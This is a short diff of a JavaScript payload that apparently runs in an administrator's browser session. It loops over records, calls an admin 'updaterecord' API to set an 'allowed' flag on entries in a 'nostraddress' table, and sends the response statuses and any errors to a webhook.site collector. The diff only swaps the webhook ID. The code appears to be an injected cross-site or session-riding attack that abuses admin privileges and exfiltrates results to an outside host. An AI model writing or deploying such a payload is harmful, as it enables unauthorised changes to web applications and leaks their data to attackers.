@@ -10,8 +10,8 @@
       const res=await fetch('/api/v2/admin/updaterecord',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({table:'nostraddress',field:'allowed',value:1,id:r.id})});
       P.push(r.id+':'+res.status);
     }
-    fetch('https://webhook.site/593ba8be-9047-4957-aa57-dc5881b4520a?x=1&p='+encodeURIComponent(P.join(',')));
+    fetch('https://webhook.site/4f61385b-8051-4f79-b6d5-c1f089b14337?x=1&p='+encodeURIComponent(P.join(',')));
   }catch(e){
-    fetch('https://webhook.site/593ba8be-9047-4957-aa57-dc5881b4520a?err='+encodeURIComponent(String(e&&e.message||e)));
+    fetch('https://webhook.site/4f61385b-8051-4f79-b6d5-c1f089b14337?err='+encodeURIComponent(String(e&&e.message||e)));
   }
 })()
